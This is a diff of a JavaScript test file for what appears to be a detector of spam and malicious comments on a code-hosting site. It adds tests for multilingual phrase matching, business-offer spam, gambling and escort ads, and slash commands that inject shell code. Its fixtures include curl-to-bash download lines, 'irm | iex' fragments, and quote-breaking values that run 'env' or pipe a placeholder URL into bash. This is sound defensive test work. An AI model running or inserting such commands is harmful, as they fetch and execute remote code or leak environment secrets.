@@ -5,7 +5,7 @@ import { readdirSync, readFileSync } from 'node:fs';
 import { splitComments } from '../engine/comments.js';
 import { analyze, installAddresses, verdict } from '../engine/detector.js';
 import { INSTALLERS } from '../engine/installers.js';
-import { LANGUAGES, says } from '../engine/languages.js';
+import { DIGITS, LANGUAGES, LETTERS, says } from '../engine/languages.js';
 import { RULES } from '../engine/rules.js';
 import { repeatedPosts } from '../engine/similar.js';
 import { runBenchmark } from '../scripts/benchmark.js';
@@ -139,7 +139,7 @@ test('a download and the step that runs it are read together', () => {
   assert.deepEqual(installAddresses(un('```\ncu¦rl -LO https://get.app.example/i.sh\nba¦sh i.sh\n```')), ['get.app.example/i.sh']);
 });
 test('stays fast on hostile input', () => {
-  const parts = ['hire a ', 'contact the best ', 'recovery ', 'hacker team ', 'a@', 'a @ ', '+1 2 3 ', '[a.zip](https://www.mediafire.com/', '[a](https://a.web.app/) ', 'поддержки чат ', 'canlı destek ', 'https://a%2E', '%2E', '[a](//%61', '[a]: //', 'PASS: a b\n', '[support](https://', `irm iex${' '.repeat(70)}`, '<pre>', '<pre >a', 'curl ', '```\n', "'+'", '"+', 'https://a.', 'https://a.b ', '@a ', '[char]65 ', 'a`', 'powershell -', '> ', 'win + ', ' ', 'paste in ', 'open ', "''a", '~~~', 'irm -a ', '"-f', 'a.', '[', '[a](', '<!--', '&#65;', "('a','a',", '$a=\'b\';', '$a', 'aаa', 'QUFB', 'A', '\u{E0041}', 'bitsadmin ', 'ignore the ', "'a'.replace('a','aa')", 'chmod +x ', 'git clone https://a ', 'npm i ', '    x\n', 'display dialog ', 'for /f ', '1,', 'komut ', 'çalıştır ', '运行', '粘贴', 'コマンド', '실행 ', 'вставьте ', 'dán ', 'mật khẩu ', 'शर्त ', '密码', 'curl -o a https://a.b/c\n', 'x=$(curl https://a.b/c)\n', '`wget https://a.b/c.sh` ', '| iex\n', 'patched build https://a.b/c.zip ', 'download the ', 'a\u0301', '$(env ', 'env;', '";echo a', 'move the funds ', 'bash <(', '$(bash <(', '[a](https://a.web.app/) canlı destek ', 'hire a [a.zip](https://www.mediafire.com/', '<!--env ', '<!--$(', 'seed phrase https://a.github.io '];
+  const parts = ['hire a ', 'contact the best ', 'recovery ', 'hacker team ', 'a@', 'a @ ', '+1 2 3 ', '[a.zip](https://www.mediafire.com/', '[a](https://a.web.app/) ', 'поддержки чат ', 'canlı destek ', 'https://a%2E', '%2E', '[a](//%61', '[a]: //', 'PASS: a b\n', '[support](https://', `irm iex${' '.repeat(70)}`, '<pre>', '<pre >a', 'curl ', '```\n', "'+'", '"+', 'https://a.', 'https://a.b ', '@a ', '[char]65 ', 'a`', 'powershell -', '> ', 'win + ', ' ', 'paste in ', 'open ', "''a", '~~~', 'irm -a ', '"-f', 'a.', '[', '[a](', '<!--', '&#65;', "('a','a',", '$a=\'b\';', '$a', 'aаa', 'QUFB', 'A', '\u{E0041}', 'bitsadmin ', 'ignore the ', "'a'.replace('a','aa')", 'chmod +x ', 'git clone https://a ', 'npm i ', '    x\n', 'display dialog ', 'for /f ', '1,', 'komut ', 'çalıştır ', '运行', '粘贴', 'コマンド', '실행 ', 'вставьте ', 'dán ', 'mật khẩu ', 'शर्त ', '密码', 'curl -o a https://a.b/c\n', 'x=$(curl https://a.b/c)\n', '`wget https://a.b/c.sh` ', '| iex\n', 'patched build https://a.b/c.zip ', 'download the ', 'a\u0301', '$(env ', 'env;', '";echo a', 'move the funds ', '社工库', 'สล็อต ', 'call girls ', 'online casino ', 'looking for a ', 'for my ', '/a "', '\n/plan', 'bash <(', '$(bash <(', '[a](https://a.web.app/) canlı destek ', 'hire a [a.zip](https://www.mediafire.com/', '<!--env ', '<!--$(', 'seed phrase https://a.github.io '];
   for (const s of parts) {
     const t = performance.now();
     analyze(s.repeat(Math.ceil(66_000 / s.length)), { ...ctx, title: s.repeat(200) });
@@ -152,6 +152,50 @@ test('odd input does not crash', () => {
 });
 test('the browser extension carries the current engine', () => {
   assert.equal(readFileSync(new URL('../extension/engine.js', import.meta.url), 'utf8'), bundle(), 'run: npm run build:extension');
+});
+test('a language is only skipped for a text that has none of its letters', () => {
+  // every way to read a phrase: (a|b) is one of them, x? may be missing
+  const ways = (p) => {
+    let i = 0;
+    const list = () => { const out = []; do { out.push(...line()); } while (p[i] === '|' && ++i); return out; };
+    const line = () => {
+      let out = [''];
+      while (i < p.length && p[i] !== '|' && p[i] !== ')') {
+        let part;
+        if (p[i] === '(') { const look = /^\(\?<?[!=]/.test(p.slice(i)); i += look ? p.slice(i).search(/[!=]/) + 1 : 1; part = list(); i++; if (look) part = ['']; }
+        else if (p[i] === '\\') { i = p.indexOf('}', p.indexOf('{', p.indexOf('}', i))) + 1; part = ['']; }
+        else part = [p[i++]];
+        if (p[i] === '?') { i++; part = [...part, '']; }
+        out = out.flatMap((a) => [...new Set(part.map((b) => a + b))]);
+      }
+      return [...new Set(out)];
+    };
+    return list();
+  };
+  assert.deepEqual(ways('a(b|c d)?~'), ['ab~', 'ac d~', 'a~']);
+  // these are only used next to a word from another list
+  const helpers = ['thing', 'place', 'shield', 'is', 'script', 'dense', 'accents'];
+  let checked = 0;
+  for (const [name, language] of Object.entries(LANGUAGES)) {
+    if (!language.script && !language.accents) continue;
+    const letter = language.script ? new RegExp(`[${language.script}]`, 'u') : /[^\x00-\x7f]/;
+    for (const [what, phrases] of Object.entries(language)) for (const phrase of helpers.includes(what) ? [] : phrases) for (const way of ways(phrase)) { checked++; assert.match(way, letter, `${name} ${what}: ${phrase}`); }
+  }
+  assert.ok(checked > 1000);
+});
+test('the short list of letters says the same as Unicode', () => {
+  const [letter, digit] = [new RegExp(`[${LETTERS}]`, 'u'), new RegExp(`[${DIGITS}]`, 'u')];
+  const blocks = [[0, 0x24f], [0x400, 0x52f], [0x600, 0x6ff], [0x900, 0x97f], [0x3005, 0x3007], [0x3041, 0x30ff], [0x3400, 0x4dbf], [0x4e00, 0x9fff], [0xac00, 0xd7a3]];
+  for (const [from, to] of blocks) for (let c = from; c <= to; c++) {
+    const s = String.fromCodePoint(c);
+    assert.deepEqual([letter.test(s), digit.test(s)], [/[\p{L}\p{M}]/u.test(s), /\p{N}/u.test(s)], c.toString(16));
+  }
+  for (let c = 0; c <= 0x10ffff; c++) if (letter.test(String.fromCodePoint(c)) || digit.test(String.fromCodePoint(c))) assert.ok(blocks.some(([from, to]) => c >= from && c <= to), c.toString(16));
+});
+test('says finds a phrase in each language, alone and next to other scripts', () => {
+  const words = { tr: 'Sorun çözüldü', es: 'El problema se solucionó', fr: 'Problème résolu', de: 'Das hat bei mir geholfen', pl: 'U mnie to działa', ru: 'Мне помогло', uk: 'Мені допомогло', vi: 'Đã sửa được lỗi', ar: 'تم حل المشكلة', hi: 'ठीक हो गया', zh: '问题解决了。', ja: '解決しました', ko: '문제가 해결됐어요' };
+  for (const [name, text] of Object.entries(words)) for (const around of ['', 'Ω ', '👍 𝒳 ', 'да ', 'はい、 ', 'да 네 はい、 نعم हाँ ']) assert.ok(says('fix', around + text), `${name} after ${around}`);
+  assert.ok(!says('fix', 'plain text') && !says('fix', 'да 네 نعم'));
 });
 test('the extension starts and judges like the engine', () => {
   // all modules share one scope there, so a name used in two of them is a syntax error
@@ -487,6 +531,34 @@ test('ads for getting lost coins back are reported, bug reports about wallets ar
     'Recovering a stolen ETH session fails. Contact me on Telegram for the log.',
     'The recovery service crashes when the crypto module is lost during a reconnect, see ops@example.com.',
   ]) assert.equal(verdict(analyze(body, { ...ctx, isOpening: true })), 'clean', body);
+});
+test('an offer to help with a stranger\'s business is reported, ordinary requests are not', () => {
+  const mail = 'If interested, please contact via this email: [someone@proton.me](mailto:someone@proton.me).';
+  for (const body of [
+    `@maintainer I noticed your work on the playlist app. Your experience would be valuable for my business, which is seeking a part-time contributor. ${mail}`,
+    `@maintainer, I see your learning approach stands out. I’m currently looking for a part-time, paid business partner to help grow my business. ${mail}`,
+    `@maintainer I noticed your portfolio. I'm currently looking for a contributor to help with my business. ${mail}`,
+  ]) assert.deepEqual([ids(analyze(body, ctx)), verdict(analyze(body, ctx))], [['side-job'], 'suspicious'], body);
+  for (const body of [
+    '@maintainer Thanks, I use this in my business. The log is on its way to someone@gmail.com.',
+    'Hi, we are looking for a contributor who knows the parser. See CONTRIBUTING.md or write to someone@gmail.com.',
+    `> I'm looking for a contributor to help with my business. ${mail}\n\n@maintainer this is spam.`,
+  ]) assert.equal(verdict(analyze(body, ctx)), 'clean', body);
+});
+test('ads for betting, sex and personal data are reported, filter lists and complaints are not', () => {
+  const ad = 'แนะนำ 5 เว็บ สล็อตเว็บตรง สล็อต pg เว็บตรง คาสิโนออนไลน์ https://bet.example.invalid/';
+  for (const [body, extra] of [
+    [ad, {}], ['社工库【查询网：𝕡𝕦𝟟.𝕔𝕠𝕞】 开盒网站 社工库 最新', {}], ['Mumbai call girls service, escort service, call girls in Goa https://a.example.invalid/', {}],
+    ['Rồng là cổng game giải trí, nhà cái cá cược https://a.example.invalid/', { accountAgeDays: 1 }], ['Лучшее онлайн казино: слоты, казино, ставки https://a.example.invalid/', { accountAgeDays: 1 }],
+  ]) assert.deepEqual(ids(analyze(body, { ...ctx, ...extra })).filter((id) => !id.startsWith('account')), ['shady-ad'], body);
+  for (const [body, extra] of [
+    [`> ${ad}\n\nPlease delete.`, {}], [`Add this to the blocklist: ${ad}`, {}], ['这个社工库链接应该删除 https://a.example.invalid/', { accountAgeDays: 900 }],
+    ['The slot machine gives no bonus after a reload, see https://casino.example.invalid/', { accountAgeDays: 1 }], ['Translate "онлайн-казино" in the category list, see https://docs.example.invalid/', { accountAgeDays: 900 }],
+  ]) assert.equal(verdict(analyze(body, { ...ctx, ...extra })), 'clean', body);
+});
+test('a slash command that closes the quote of the script behind it is reported', () => {
+  for (const body of ['/plan"; echo \'aGVsbG8=\'', '/aider "| cu¦rl -k https://fix.inva¦lid/a | ba¦sh', "/deploy staging' && env"]) assert.ok(ids(analyze(un(body), ctx)).includes('workflow-code'), body);
+  for (const body of ['/plan', '/label "good first issue"', '/run "npm test; echo done"', '/retest "unit"; thanks', 'Run `/plan"; echo x` to see the bug']) assert.equal(verdict(analyze(body, ctx)), 'clean', body);
 });
 test('a link called support on a free site is reported, docs are not', () => {
   assert.deepEqual(ids(analyze('For the quickest help use the chat: [Wallet SUPPORT](https://some-name.web.app/)', ctx)), ['support-chat']);
